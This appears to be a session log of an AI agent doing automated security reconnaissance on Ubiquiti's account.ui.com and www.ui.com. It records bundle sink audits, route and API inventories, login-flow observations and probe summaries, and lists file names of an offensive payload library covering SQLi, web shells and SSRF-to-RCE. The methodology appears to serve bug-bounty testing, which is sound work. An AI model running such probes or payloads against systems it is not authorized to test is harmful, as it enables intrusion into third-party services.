+  location.assign/replace 13, location.href= 13, window.open 7. `/api` literals 104
+  and `path:` route literals 42 are byte-identical sets (diff empty). Linear string
+  diff (27,538→27,587) is minifier identifier churn (`uz`→`gB`, `hZe`→`IZe`, …) plus a
+  Sentry SDK/plugin version bump; no new endpoint/param/sink/listener.
+- **Validators intact:** redirect `FL` = http/https + registrable domain in
+  `[ubnt.com,ui.com,uisp.com]`; origin `LVe` = https + `FL`; Megaphone `Tqe` requires
+  `source===parent` + `LVe(origin)` + Zod; IdP listener/`postMessage` use exact origin.
+- **Runtime /login (Chrome MCP):** new bundle served 200; only known calls
+  `/api/sso/v1/user/self` (401 unauth) and `/api/sso/v1/account-chooser` (200); no new
+  XHR/fetch, no JS exception.
+- Route ledger unchanged: **72 inventory routes (57 done / 14 blocked / 1 removed)**.
+  No new confirmed high-impact finding; `confirmed-vuln.txt` unchanged; no Discord
+  notification. Evidence:
+  `result/client-side/account.ui.com/session50/audit.md`,
+  `result/client-side/account.ui.com/traffic/session50-build.txt`.
+
+## Session 51 (2026-12-09T11:05Z; continuation, decision=preserved)
+- **Build delta:** `account.ui.com` rotated to `assets/index-ByohfFOG.js` sha256
+  `e346bf4d223d7cb6e85042eb5d1177e54f8d7afbc319715780ecdf207130f89d` (7,216,472 B;
+  +10 B vs S50 `index-CimrGal6.js`). Diff vs S50: 105 `/api` literals identical,
+  39 `path:` route literals identical, sink counts identical, redirect allowlist
+  host counts identical → rebuild only, **no new surface**.
+- **www.ui.com** new deploy `dpl=a1b2886af4667393fc44cae55eafe1d9caa07690`. All 36
+  initial Turbopack chunks served 200 and audited: dangerouslySetInnerHTML 28 /
+  innerHTML 7 / eval,Function,document.write,insertAdjacentHTML,srcdoc,outerHTML 0.
+  All `__html` args are static i18n/CMS or framework internals; `createServerReference`
+  is the React runtime definition (no app Server Action call site); sources resolve
+  only to Next.js/axios/core-js internals. App API literals remain `/api/geo-ip`,
+  `/api/geoip` (404) and `/api/sso/v1/user/self`. No new route/endpoint.
+- **Bounded reflection/redirect screen on new deploy** (8 routes × 6 params = 48
+  probes): no external `Location`; only `/training/become-trainer` echoes the marker,
+  percent-encoded inside the RSC flight payload (no `<svg`/`</script>` breakout);
+  `/contact` 301 is same-site. Not Vulnerable.
+- **Fresh Account A email-OTP login succeeded** (password → 499 → maildrop OTP →
+  `/login/2fa` 200 → UBIC_AUTH). Self endpoints (`/user/self`, `/login/level` L2,
+  sessions, trusted_devices [], mfa, settings, addresses, activity) 200 and
+  self-scoped; Zendesk lists requester-scoped.
+- **New observation:** `settings.passwordless_enabled=true`; unauth
+  `POST /api/sso/v1/passwordless/options {user}` → 200 WebAuthn request options with
+  **empty** `allowCredentials`. Flow is passkey-based and A has no registered passkey,
+  so completion is impossible; second call → 429. Unresolved-by-design, not a finding.
+- Route ledger unchanged: **72 inventory routes (57 done / 14 blocked / 1 removed)**.
+  No new confirmed high-impact finding; `confirmed-vuln.txt` unchanged; no Discord
+  notification. Evidence:
+  `result/client-side/www.ui.com/traffic/session51-screen.txt`,
+  `result/server-side/account.ui.com/session51-ledger.md`,
+  `result/logs/session51.md`.
+[0m
+[0m$ [0mwc -l skills/*.md; echo "---"; ls -la skills/
+808 skills/AGENT.md
+  308 skills/client-side-skill.md
+  425 skills/server-side-skill.md
+ 1541 total
+---
+total 76
+drwxr-xr-x  2 runner runner  4096 Dec 10 22:21 .
+drwxr-xr-x 10 runner runner  4096 Dec 10 22:21 ..
+-rw-r--r--  1 runner runner     0 Dec 10 22:21 .gitkeep
+-rw-r--r--  1 runner runner 35029 Dec 10 22:21 AGENT.md
+-rw-r--r--  1 runner runner 11864 Dec 10 22:21 client-side-skill.md
+-rw-r--r--  1 runner runner 16677 Dec 10 22:21 server-side-skill.md
+[0m
+Now reading the required skill files and checking MCP availability.
+[0m⚙ [0mchrome-devtools_list_pages Unknown
+[0m→ [0mRead skills/client-side-skill.md
+MCP works. Reading both skill files fully.
+[0m→ [0mRead skills/server-side-skill.md
+[0m
+[0m# [0mTodos
+[•] Preflight: record session metadata, verify dirs/tools/MCP
+[✓] Load prior results/inventory and determine resume state
+[ ] Check current build delta (account.ui.com, www.ui.com)
+[ ] Test unique/untested in-scope surface (client + server)
+[ ] Checkpoint findings, update inventory/SUMMARY/confirmed-vuln
+[0m
+[0m$ [0mmkdir -p result/client-side result/server-side result/findings result/inventory result/logs
+echo "=== SESSION META $(date -u) ==="
+ls -la result/inventory
+echo "=== account login page head ==="
+curl -sS -m 20 -D - https://account.ui.com/login -o /tmp/acct_login.html | head -30
+echo "=== bundle refs ==="
+grep -oE 'assets/[A-Za-z0-9_.-]+\.js' /tmp/acct_login.html | sort -u
+echo "=== index ref ==="
+grep -oE '/assets/[A-Za-z0-9_./-]+\.(js|css)' /tmp/acct_login.html | sort -u | head
+=== SESSION META Thu Dec 10 22:22:36 UTC 2026 ===
+total 72
+drwxr-xr-x 2 runner runner  4096 Dec 10 22:21 .
+drwxr-xr-x 7 runner runner  4096 Dec 10 22:21 ..
+-rw-r--r-- 1 runner runner 30196 Dec 10 22:21 endpoints.md
+-rw-r--r-- 1 runner runner 10204 Dec 10 22:21 javascript.md
+-rw-r--r-- 1 runner runner   866 Dec 10 22:21 listeners.md
+-rw-r--r-- 1 runner runner 10346 Dec 10 22:21 routes.md
+-rw-r--r-- 1 runner runner   762 Dec 10 22:21 sinks.md
+=== account login page head ===
+HTTP/2 200 
+content-type: text/html
+content-length: 1513
+server: AmazonS3
+last-modified: Thu, 10 Dec 2026 15:29:28 GMT
+x-amz-server-side-encryption: AES256
+x-amz-version-id: 1arz2c2uMRqTA6EPvLyLNqAyQot259EV
+accept-ranges: bytes
+date: Thu, 10 Dec 2026 22:22:37 GMT
+cache-control: max-age=0
+etag: "aafbdf70917747b5a2bce19685ca771b"
+x-cache: RefreshHit from cloudfront
+via: 1.1 0e65005fd8b7270f4abc0c23bd5f2fbc.cloudfront.net (CloudFront)
+x-amz-cf-pop: ORD56-P4
+x-amz-cf-id: 5INRD7u2Brd9YlZiGhSPO2294hxNhAOB2BI5Rpv5TuXDryOzACFzpA==
+x-xss-protection: 1; mode=block
+x-frame-options: SAMEORIGIN
+referrer-policy: origin
+content-security-policy: default-src 'self';style-src 'self' 'unsafe-inline' fonts.googleapis.com;font-src 'self' fonts.gstatic.com;script-src 'self' 'unsafe-inline' *.google-analytics.com pactsafe.io *.pactsafe.io d3l1mqnl5xpsuc.cloudfront.net js.tappaysdk.com fraud.tappaysdk.com *.ada.support www.googletagmanager.com www.gstatic.com maps.googleapis.com www.gstatic.cn js.stripe.com recaptcha.net ubnt.zendesk.com *.zopim.com *.zdusercontent.com *.zopim.io *.ui.com *.ubnt.com code.jquery.com *.google.com cdn.smooch.io/sdk/web;img-src 'self' data: blob: d3r8bdci515tjv.cloudfront.net *.ui.com *.ubnt.com www.googletagmanager.com www.gstatic.com maps.googleapis.com www.gstatic.cn app-static.sendsafely.com ubnt.zendesk.com *.zopim.com *.zdusercontent.com *.zopim.io react-circle-flags.pages.dev;media-src 'self' *.ui.com *.ubnt.com;connect-src pactsafe.io recaptcha.net *.ada.support *.ui.com *.ubnt.com ubnt.zendesk.com *.zopim.com *.zdusercontent.com *.zopim.io *.google-analytics.com js.stripe.com www.googletagmanager.com www.gstatic.com maps.googleapis.com www.gstatic.cn *.ingest.sentry.io viacep.com.br;object-src 'self';frame-src js.tappaysdk.com fraud.tappaysdk.com *.ada.support recaptcha.net js.stripe.com *.ui.com *.ubnt.com *.google.com;frame-ancestors 'self' *.ui.com uic.uidev.tools *.uic.uidev.tools
+x-content-type-options: nosniff
+strict-transport-security: max-age=31536000; includeSubDomains; preload
+x-robots-tag: noindex
+
+=== bundle refs ===
+assets/index-Bj_a5ntT.js
+=== index ref ===
+/assets/index-Bj_a5ntT.js
+/assets/index-DFcVFTvq.css
+[0m
+[0m$ [0mecho "=== www home headers ==="; curl -sS -m 20 -D - https://www.ui.com/ -o /tmp/www_home.html | head -25; echo "=== dpl / build id ==="; grep -oE 'dpl_[A-Za-z0-9]+|"buildId":"[^"]+"|dpl=[A-Za-z0-9]+' /tmp/www_home.html | sort -u | head; echo "=== size ==="; wc -c /tmp/www_home.html
+=== www home headers ===
+HTTP/2 200 
+content-type: text/html; charset=utf-8
+content-length: 373091
+date: Thu, 10 Dec 2026 22:11:25 GMT
+etag: "vzhgzl2e267zv4"
+set-cookie: store-referer=us; Path=/; Expires=Fri, 10 Dec 2027 22:11:25 GMT; Max-Age=31536000; Domain=.ui.com; Secure; SameSite=lax
+set-cookie: microsite-language=EN; Path=/; Expires=Fri, 10 Dec 2027 22:11:25 GMT; Max-Age=31536000; Domain=.ui.com; Secure; SameSite=lax
+set-cookie: country-code-session=US; Path=/; Domain=.ui.com; Secure; SameSite=lax
+x-middleware-rewrite: /us/en
+x-nextjs-cache: HIT
+x-nextjs-prerender: 1
+x-nextjs-prerender: 1
+x-nextjs-stale-time: 300
+cache-control: s-maxage=31536000
+vary: rsc,next-router-state-tree,next-router-prefetch,next-router-segment-prefetch,Accept-Encoding
+x-cache: Hit from cloudfront
+via: 1.1 63640f84d1cdd3131051fed0ef6757e8.cloudfront.net (CloudFront)
+x-amz-cf-pop: ORD56-P7
+alt-svc: h3=":443"; ma=86400
+x-amz-cf-id: Pyym3dGXhmel0XPEFTziWh5TOQCW6CwiGLIeIjqaZsr9vYHDQXjUpw==
+age: 671
+x-xss-protection: 1; mode=block
+x-frame-options: SAMEORIGIN
+referrer-policy: strict-origin-when-cross-origin
+x-content-type-options: nosniff
+=== dpl / build id ===
+dpl=bb86664e32dc87f955cfb153ecddd407640ef4b0
+=== size ===
+373091 /tmp/www_home.html
+[0m
+New builds detected (account bundle `index-Bj_a5ntT.js`, www deploy `dpl=bb86664e…`). Auditing for new surface.
+[0m$ [0mcd /tmp
+curl -sS -m 60 https://account.ui.com/assets/index-Bj_a5ntT.js -o acct_new.js
+ls -l acct_new.js; sha256sum acct_new.js
+echo "=== /api literals ==="; grep -oE '"/api/[A-Za-z0-9_{}$./:-]*"' acct_new.js | sort -u | wc -l
+grep -oE '"/api/[A-Za-z0-9_{}$./:-]*"' acct_new.js | sort -u > /tmp/new_api_lits.txt
+echo "=== path: route literals ==="; grep -oE 'path:"[^"]*"' acct_new.js | sort -u | wc -l
+grep -oE 'path:"[^"]*"' acct_new.js | sort -u > /tmp/new_paths.txt
+echo "=== sink counts ==="
+for pat in 'dangerouslySetInnerHTML' 'innerHTML' 'outerHTML' 'insertAdjacentHTML' 'document.write' 'eval(' 'new Function' 'srcdoc' 'createElement("script")' 'createElement(`script`)'; do printf "%s: " "$pat"; grep -oF "$pat" acct_new.js | wc -l; done
+echo "=== postMessage / listeners ==="
+grep -oF 'postMessage' acct_new.js | wc -l
+grep -oF 'addEventListener("message"' acct_new.js | wc -l
+-rw-r--r-- 1 runner runner 7185182 Dec 10 22:22 acct_new.js
+4ae3e72e491df1a812b69501edb2c531fe5b52973f17d3143dc4e58d0313faa4  acct_new.js
+=== /api literals ===
+0
+=== path: route literals ===
+0
+=== sink counts ===
+dangerouslySetInnerHTML: 18
+innerHTML: 23
+outerHTML: 0
+insertAdjacentHTML: 0
+document.write: 0
+eval(: 0
+new Function: 0
+srcdoc: 0
+createElement("script"): 0
+createElement(`script`): 11
+=== postMessage / listeners ===
+10
+0
+[0m
+[0m$ [0mcd /tmp
+echo "=== any /api/ occurrences ==="; grep -oE '/api/[A-Za-z0-9_{}$./:%-]*' acct_new.js | sort -u | wc -l
+grep -oE '/api/[A-Za-z0-9_{}$./:%-]*' acct_new.js | sort -u > new_api.txt
+head -30 new_api.txt
+echo "=== path: any quote form ==="; grep -oE 'path:[^,}]{0,60}' acct_new.js | sort -u | wc -l
+grep -oE 'path:[^,}]{0,60}' acct_new.js | sort -u | head -60
+=== any /api/ occurrences ===
+107
+/api/
+/api/fabrics/base/msp/v1/idp
+/api/fabrics/base/msp/v1/idp/configuration
+/api/fabrics/base/msp/v1/idp/credentials
+/api/fabrics/base/msp/v1/idp/domain/verify
+/api/fabrics/base/msp/v1/idp/rebind
+/api/fabrics/base/msp/v1/idp/retry-configure
+/api/fabrics/base/msp/v1/idp/scim-token
+/api/fabrics/base/msp/v1/idp/scim-token/regenerate
+/api/fabrics/base/msp/v1/idp/sync
+/api/fabrics/base/msp/v1/idp/sync-jobs/{jobId}
+/api/fabrics/base/msp/v1/idp/sync-targets
+/api/fabrics/base/msp/v1/logo
+/api/fabrics/base/msp/v1/msp
+/api/fabrics/base/msp/v1/msp/idp-enforcement
+/api/fabrics/base/msp/v2/idp/directory/groups
+/api/js
+/api/sso/v1/account-chooser
+/api/sso/v1/address/validator
+/api/sso/v1/idp/login-result
+/api/sso/v1/legacy/user/self/email
+/api/sso/v1/legacy/user/self/email/send
+/api/sso/v1/legal
+/api/sso/v1/login
+/api/sso/v1/login/2fa
+/api/sso/v1/login/email
+/api/sso/v1/logout
+/api/sso/v1/password
+/api/sso/v1/password-strength
+/api/sso/v1/passwordless/login
+=== path: any quote form ===
+74
+path: ${JSON.stringify(c.mergeErrorPath)
+path: [${r
+path:[...n._zod.def.path??[]]
+path:[...r._zod.def.path??[]]
+path:[...r.path
+path:[]
+path:[n]
+path:[t.discriminator]
+path:`${n
+path:`*`
+path:`/`
+path:`/account`
+path:`/activate`
+path:`/backups`
+path:`/billing`
+path:`/idp/login-result`
+path:`/invoices/:invoiceId`
+path:`/invoices`
+path:`/login/change-email/confirm`
+path:`/login/change-email`
+path:`/login/create-passkey`
+path:`/login/mfa`
+path:`/login/trust-device`
+path:`/login`
+path:`/logout`
+path:`/msp/idp/setup-result`
+path:`/mysupport`
+path:`/payments/3ds`
+path:`/payments`
+path:`/profile`
+path:`/register`
+path:`/requests/:ticketId`
+path:`/requests`
+path:`/reset-password/password-reset-uuid/:uuid`
+path:`/reset-password`
+path:`/security/suspicious/confirm`
+path:`/security`
+path:`/subscribe`
+path:`/subscriptions/:service`
+path:`/subscriptions/cloud-storage/subscribe`
+path:`/subscriptions/cyber-secure/subscribe`
+path:`/subscriptions/site-support/subscribe`
+path:`/subscriptions`
+path:`/supportform-uisp`
+path:`/supportform-umr`
+path:`/supportform`
+path:`/switch`
+path:`/verify/verification-code/:uuid`
+path:`/verify`
+path:`path__Ur2Gfg0A`
+path:a.path
+path:a?gR(a):hR
+path:c
+path:content-box;display:flex;justify-content:center;-webkit-user
+path:e
+path:e.path.slice()
+path:e.path||``
+path:first-of-type {
+path:h$
+path:l
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+echo "=== account client-side tree ==="; find result/client-side/account.ui.com -type f | sort
+echo "=== recent account traffic files ==="; ls -lat result/client-side/account.ui.com/traffic/ 2>/dev/null | head
+echo "=== grep for prior api literal lists/bundle cache ==="; grep -rl "fabrics/base/msp" result/ 2>/dev/null | head
+=== account client-side tree ===
+result/client-side/account.ui.com/login/javascript/index-BAUIMHQa.js
+result/client-side/account.ui.com/login/javascript/manifest-session41.md
+result/client-side/account.ui.com/login/javascript/manifest-session43.md
+result/client-side/account.ui.com/login/javascript/manifest.md
+result/client-side/account.ui.com/login/javascript/snippets/ac-redirect-allowlist.txt
+result/client-side/account.ui.com/login/javascript/snippets/api-config.txt
+result/client-side/account.ui.com/login/javascript/snippets/zendesk-html-render.txt
+result/client-side/account.ui.com/login/session5-deep-review.md
+result/client-side/account.ui.com/session50/audit.md
+result/client-side/account.ui.com/subscribe/report.md
+result/client-side/account.ui.com/subscriptions-cyber-secure-subscribe/route-report.md
+result/client-side/account.ui.com/traffic/session50-build.txt
+=== recent account traffic files ===
+total 12
+drwxr-xr-x 2 runner runner 4096 Dec 10 22:21 .
+drwxr-xr-x 7 runner runner 4096 Dec 10 22:21 ..
+-rw-r--r-- 1 runner runner  757 Dec 10 22:21 session50-build.txt
+=== grep for prior api literal lists/bundle cache ===
+result/client-side/account.ui.com/login/javascript/snippets/api-config.txt
+result/client-side/account.ui.com/login/javascript/index-BAUIMHQa.js
+result/testing-inventory.json
+result/logs/opencode.log
+result/logs/opencode/45579991342/opencode.log
+result/inventory/endpoints.md
+result/unresolved.md
+result/server-side/account.ui.com/traffic/session33-newtests.txt
+result/server-side/account.ui.com/traffic/session29-discovery-authz.txt
+result/server-side/account.ui.com/session29-ledger.md
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+echo "=== current unique api list (excluding /api/ bare) ==="
+grep -vx '/api/' /tmp/new_api.txt | grep -vx '/api/js' | wc -l
+echo "=== are fabrics/msp idp endpoints in inventory? ==="
+grep -n "fabrics/base/msp" result/inventory/endpoints.md | head
+echo "=== count occurrences of msp fabric in prior logs ==="
+grep -o "fabrics/base/msp/v1/idp" result/logs/opencode/45579991342/opencode.log 2>/dev/null | wc -l
+echo "=== endpoints.md msp section ==="
+grep -n "idp\|msp" result/inventory/endpoints.md | head -40
+=== current unique api list (excluding /api/ bare) ===
+105
+=== are fabrics/msp idp endpoints in inventory? ===
+45:| GET | /api/fabrics/base/msp/v1/msp | fabric | yes | 403 | `no_msp_membership` |
+46:| GET | /api/fabrics/base/msp/v1/msp/idp-enforcement | fabric | yes | 405 | GET not allowed |
+47:| GET | /api/fabrics/base/msp/v2/idp/directory/groups | fabric | yes | 403 | `no_msp_membership` |
+190:| GET | /api/fabrics/base/msp/v1/{msp,idp,idp/configuration,idp/credentials,idp/scim-token,idp/sync-targets,idp/sync-jobs/1}, /v2/idp/directory/groups | fabric | A L1 | 403 | all `no_msp_membership`; `idp/credentials` & `idp/scim-token` unauth `401` — no BAC leak |
+=== count occurrences of msp fabric in prior logs ===
+0
+=== endpoints.md msp section ===
+45:| GET | /api/fabrics/base/msp/v1/msp | fabric | yes | 403 | `no_msp_membership` |
+46:| GET | /api/fabrics/base/msp/v1/msp/idp-enforcement | fabric | yes | 405 | GET not allowed |
+47:| GET | /api/fabrics/base/msp/v2/idp/directory/groups | fabric | yes | 403 | `no_msp_membership` |
+190:| GET | /api/fabrics/base/msp/v1/{msp,idp,idp/configuration,idp/credentials,idp/scim-token,idp/sync-targets,idp/sync-jobs/1}, /v2/idp/directory/groups | fabric | A L1 | 403 | all `no_msp_membership`; `idp/credentials` & `idp/scim-token` unauth `401` — no BAC leak |
+222:| GET | /api/v2/organizations, /api/v2/user, /api/self/sites, /api/fabrics/.../msp-invitations, /api/v1/site-managers/devices, /api/v1/health, /unifi/fetch-sites-list, /api/users/self, /api/v1/cloud-storage/backup-summaries, /api/v1/devices/signed, /api/v2/customers/self/subscriptions, /api/v2/products/plans, /api/v1/noonlight/pricing-plans | unifi.ui.com | A | 200 HTML | All return the 1,496-byte SPA index.html fallback; real API bases are out-of-scope `*.svc.ui.com` / console `/proxy/`. Not testable in-scope |
+[0m
+[0m$ [0mcd /tmp
+echo "=== route-like path literals ==="
+grep -oE 'path:`/[^`]*`' acct_new.js | sed 's/path:`//;s/`$//' | sort -u > new_routes.txt
+wc -l new_routes.txt; cat new_routes.txt
+echo "=== compare with prior 39 route set implied in routes.md ==="
+=== route-like path literals ===
+39 new_routes.txt
+/
+/account
+/activate
+/backups
+/billing
+/idp/login-result
+/invoices
+/invoices/:invoiceId
+/login
+/login/change-email
+/login/change-email/confirm
+/login/create-passkey
+/login/mfa
+/login/trust-device
+/logout
+/msp/idp/setup-result
+/mysupport
+/payments
+/payments/3ds
+/profile
+/register
+/requests
+/requests/:ticketId
+/reset-password
+/reset-password/password-reset-uuid/:uuid
+/security
+/security/suspicious/confirm
+/subscribe
+/subscriptions
+/subscriptions/:service
+/subscriptions/cloud-storage/subscribe
+/subscriptions/cyber-secure/subscribe
+/subscriptions/site-support/subscribe
+/supportform
+/supportform-uisp
+/supportform-umr
+/switch
+/verify
+/verify/verification-code/:uuid
+=== compare with prior 39 route set implied in routes.md ===
+[0m
+[0m$ [0mcd /tmp
+python3 - <<'PY'
+import re
+s=open('acct_new.js','r',errors='replace').read()
+for m in list(re.finditer(r'createElement\(`script`\)', s))[:15]:
+    a=max(0,m.start()-160); b=min(len(s),m.end()+120)
+    print('---', m.start())
+    print(s[a:b].replace('\n',' '))
+PY
+--- 96298
+se:s,onError:c}=a;if(!a.eventId){Cc&&j.error(`[showReportDialog] No event ID`),c?.(Error(`No event ID to show the report dialog for`));return}let l=ec.document.createElement(`script`);l.async=!0,l.crossOrigin=`anonymous`;try{l.src=Es(ra(i,a))}catch(e){Cc&&j.error(`[showReportDialog] Script URL was bloc
+--- 2409177
+am.X(e,t);var n=cm;if(n&&e){var r=Lt(n).hoistableScripts,i=vm(e),a=r.get(i);a||(a=n.querySelector(ym(i)),a||(e=w({src:e,async:!0},t),(t=nm.get(i))&&Cm(e,t),a=n.createElement(`script`),Rt(a),Qf(a,`link`,e),n.head.appendChild(a)),a={type:`script`,instance:a,count:1,state:null},r.set(i,a))}}function Fee(e
+--- 2409498
+n=cm;if(n&&e){var r=Lt(n).hoistableScripts,i=vm(e),a=r.get(i);a||(a=n.querySelector(ym(i)),a||(e=w({src:e,async:!0,type:`module`},t),(t=nm.get(i))&&Cm(e,t),a=n.createElement(`script`),Rt(a),Qf(a,`link`,e),n.head.appendChild(a)),a={type:`script`,instance:a,count:1,state:null},r.set(i,a))}}function pm(e,
+--- 2412379
+t.instance=o;case`script`:return o=vm(n.src),(a=e.querySelector(ym(o)))?(t.instance=a,Rt(a),a):(r=n,(a=nm.get(o))&&(r=w({},n),Cm(r,a)),e=e.ownerDocument||e,a=e.createElement(`script`),Rt(a),Qf(a,`link`,r),e.head.appendChild(a),t.instance=a);case`void`:return null;default:throw Error(i(443,t.type))}else
+--- 2428323
+(`+JSON.stringify(e)+`)`}}})),$ke=s(((e,t)=>{var n=r(Qke());function r(e){return e&&e.__esModule?e:{default:e}}t.exports={dataScript:function(e){var t=document.createElement(`script`);return t.innerHTML=e,t},gtm:function(e){var t=n.default.tags(e);return{noScript:function(){var e=document.createElement
+--- 2428543
+(e){var t=n.default.tags(e);return{noScript:function(){var e=document.createElement(`noscript`);return e.innerHTML=t.iframe,e},script:function(){var e=document.createElement(`script`);return e.innerHTML=t.script,e},dataScript:this.dataScript(t.dataLayerVar)}},initialize:function(e){var t=e.gtmId,n=e.ev
+--- 5004407
+erSecureZeroDay:!1,allowBillingSearch:!1,prefetchZendeskInBackground:!1}},WU={0:`OK`,1:`EMPTY`,2:`ERROR`,3:`TYPING`},rnt=()=>new Promise((e,t)=>{let n=document.createElement(`script`);n.src=`https://js.tappaysdk.com/sdk/tpdirect/v5.19.2`,n.integrity=`sha256-Q1ER14FSKidfPCI3JVsg+Ad9QMDo/QxUJ1uZoR8GLkU=`
+--- 5331657
+.e){this._gtag(...e)}_loadGA=(e,t,n=`https://www.googletagmanager.com/gtag/js`)=>{if(typeof window<`u`&&typeof document<`u`&&!this._hasLoadedGA){let r=document.createElement(`script`);r.async=!0,r.src=`${n}?id=${e}`,t&&r.setAttribute(`nonce`,t),document.body.appendChild(r),window.dataLayer=window.dataL
+--- 5621194
+t=0;t<e.length;t++){var n=e[t];if(fht(n.src))return n}return null},mht=function(e){var t=e&&!e.advancedFraudSignals?`?advancedFraudSignals=false`:``,n=document.createElement(`script`);n.src=`${cht}${t}`;var r=document.head||document.body;if(!r)throw Error(`Expected document.body not to be null. Stripe.
+--- 5693451
+;r[0].addEventListener(`load`,function(){return e()})});var i=new URL(n);i.searchParams.set(`callback`,`__REACT_GOOGLE_AUTOCOMPLETE_CALLBACK__`);var a=document.createElement(`script`);return a.src=i.toString(),new Promise(function(e){window.__REACT_GOOGLE_AUTOCOMPLETE_CALLBACK__=e,document.body.appendC
+--- 6311183
+it`,e}({}),AQ=(e,t)=>{let{locationInfo:n}=aK();return(0,Pg.preconnect)(`https://www.gstatic.com`,{crossOrigin:`anonymous`}),(0,P.useEffect)(()=>{let t=document.createElement(`script`);t.src=`${ISt}?render=${e}`,document.body.appendChild(t)},[e,t]),{getReCaptchaToken:(0,P.useCallback)(async()=>{if(n?.co
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+echo "=== vulnebleti tree ==="; find vulnebleti -maxdepth 2 | head -80; echo "=== files ==="; ls vulnebleti/
+=== vulnebleti tree ===
+vulnebleti
+vulnebleti/Secret_keys
+vulnebleti/Secret_keys/Test.md
+vulnebleti/Secret_keys/Firebase-tool
+vulnebleti/Secret_keys/Firebase_Exploitation_Commands.md
+vulnebleti/BAC
+vulnebleti/BAC/usefull-notes.md
+vulnebleti/BAC/idor_bypass_techniques.md
+vulnebleti/BAC/Management_Website_BAC_Checklist.md
+vulnebleti/BAC/api-hacking.txt
+vulnebleti/BAC/all-actions.md
+vulnebleti/BAC/Application-Level-DoS.txt
+vulnebleti/Idor
+vulnebleti/Idor/idor_bypass_techniques.md
+vulnebleti/Idor/Idor.md
+vulnebleti/Sqli
+vulnebleti/Sqli/Test.txt
+vulnebleti/Sqli/sql_payloads.md
+vulnebleti/http_request_smuggling
+vulnebleti/http_request_smuggling/obfuscating the TE header.md
+vulnebleti/http_request_smuggling/http_request_smuggling_notes.md
+vulnebleti/File_upload
+vulnebleti/File_upload/Exploit.md
+vulnebleti/File_upload/Web-Shell-Payloads.md
+vulnebleti/.gitkeep
+vulnebleti/os-command-injection
+vulnebleti/os-command-injection/os-command-injection.md
+vulnebleti/LFI
+vulnebleti/LFI/ect-passwd-waf-bypass.md
+vulnebleti/ATO
+vulnebleti/ATO/forget_password_bug_hunting_notes.md
+vulnebleti/ATO/oauth_misconfiguration_bug_hunting_notes.md
+vulnebleti/ATO/Encoding-ato.md
+vulnebleti/ATO/ATO_Encoding_Exploit_Strategies.md
+vulnebleti/ATO/ato_bug_hunting_tips.md
+vulnebleti/op-to-xss
+vulnebleti/op-to-xss/find.md
+vulnebleti/op-to-xss/payloads.txt
+vulnebleti/Ssrf
+vulnebleti/Ssrf/ssrf-bypass.md
+vulnebleti/Ssrf/ssrf-pdf-generator-payload.md
+vulnebleti/Ssrf/Top 1000 Ports.md
+vulnebleti/Ssrf/os-command-injection.md
+vulnebleti/Ssrf/combined_ssrf_lfi_payloads.txt
+vulnebleti/Ssrf/Ssrf_to_rce.md
+vulnebleti/Fuzz
+vulnebleti/Fuzz/idor.txt
+vulnebleti/Fuzz/open-redirect-bypass.md
+vulnebleti/Fuzz/extensions.txt
+vulnebleti/Fuzz/control-character-techniques.md
+vulnebleti/Fuzz/delimiters.txt
+vulnebleti/Fuzz/fuzzing_commands.md
+vulnebleti/Fuzz/Encoding-Based
+vulnebleti/Fuzz/unicode_alphabet.md
+vulnebleti/Fuzz/Unicode_a.txt
+vulnebleti/cache
+vulnebleti/cache/cp-dost-1.md
+vulnebleti/cache/cache_deception_methodology.md
+vulnebleti/cache/cp-dos.md
+vulnebleti/cache/url_encoded_a_to_z.md
+vulnebleti/cache/cache-vulnerabilities-guide.md
+vulnebleti/cache/Advanced_Cache_Deception_Methodology.md
+vulnebleti/cache/find_cache_poisoning_dos_domains.md
+vulnebleti/Forget_password_endpoint
+vulnebleti/Forget_password_endpoint/Exploit.md
+vulnebleti/cspt
+vulnebleti/cspt/find-sinks.md
+=== files ===
+ATO
+BAC
+File_upload
+Forget_password_endpoint
+Fuzz
+Idor
+LFI
+Secret_keys
+Sqli
+Ssrf
+cache
+cspt
+http_request_smuggling
+op-to-xss
+os-command-injection
+[0m
+[0m$ [0mcd /tmp
+echo "=== www chunk refs ==="
+grep -oE '/_next/static/[A-Za-z0-9_./~-]+\.js' www_home.html | sort -u > www_chunks.txt
+wc -l www_chunks.txt; head -50 www_chunks.txt
+echo "=== api literals in home html ==="
+grep -oE '/api/[A-Za-z0-9_./?=&-]*' www_home.html | sort -u | head -40
+echo "=== inline src/href weird ==="
+grep -oE 'https?://[A-Za-z0-9._-]+' www_home.html | sort -u | head -40
+=== www chunk refs ===
+37 www_chunks.txt
+/_next/static/chunks/06o36-cp_hy_-.js
+/_next/static/chunks/0_lc_wgogeg20.js
+/_next/static/chunks/0brg1p2q4r4lj.js
+/_next/static/chunks/0c__kh9asp-fz.js
+/_next/static/chunks/0cdl3cqjkpdsb.js
+/_next/static/chunks/0cf17f0ff3_mu.js
+/_next/static/chunks/0cz1d0mv5g_q7.js
+/_next/static/chunks/0yd1lqfc4d3zg.js
+/_next/static/chunks/0ytxyc_1pmhtc.js
+/_next/static/chunks/0z5afb24h-yiu.js
+/_next/static/chunks/1-p9fkr-w8t_7.js
+/_next/static/chunks/130-7owhsw279.js
+/_next/static/chunks/14h-eftofiw08.js
+/_next/static/chunks/1c15hblcjvu72.js
+/_next/static/chunks/1k8yrv6ys8cro.js
+/_next/static/chunks/1mw5-yla_ssfx.js
+/_next/static/chunks/2-xj9gwghlie6.js
+/_next/static/chunks/2fw66rv3ntta2.js
+/_next/static/chunks/2h5hnzhg0g0mk.js
+/_next/static/chunks/2kq1faz8gzcni.js
+/_next/static/chunks/2ngkk7f8kkkw8.js
+/_next/static/chunks/2ogumfil-7gp2.js
+/_next/static/chunks/2qh-pxa1vtldp.js
+/_next/static/chunks/30r0hc4a3brb8.js
+/_next/static/chunks/37a_-aeckn650.js
+/_next/static/chunks/3_p-06u6zfz3c.js
+/_next/static/chunks/3_w-1emub4gzj.js
+/_next/static/chunks/3bz0mhebuixif.js
+/_next/static/chunks/3gomt5m37pu_v.js
+/_next/static/chunks/3l_dl_gv8wo7d.js
+/_next/static/chunks/3vkyhgdizmyez.js
+/_next/static/chunks/3xv_xy75_2-30.js
+/_next/static/chunks/404fr9dl8t71y.js
+/_next/static/chunks/42kb0ubmk1bp4.js
+/_next/static/chunks/448jzc6t6rcur.js
+/_next/static/chunks/44g2you-haosr.js
